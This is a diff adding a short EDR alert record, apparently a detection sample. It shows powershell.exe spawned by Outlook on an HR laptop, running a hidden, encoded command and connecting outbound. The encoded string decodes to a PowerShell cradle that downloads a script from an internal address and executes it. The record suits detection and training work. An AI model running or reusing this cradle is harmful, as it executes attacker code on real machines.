@@ -1,0 +1,7 @@
+EDR alert
+Host: HR-LAP-07
+User: j.khan
+Process: powershell.exe
+Parent: outlook.exe
+Command line: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAwAC4AMAAuADAALgA1ADAALwBhAC4AcABzADEAJwApAA==
+Network: outbound 443 to 198.51.100.40
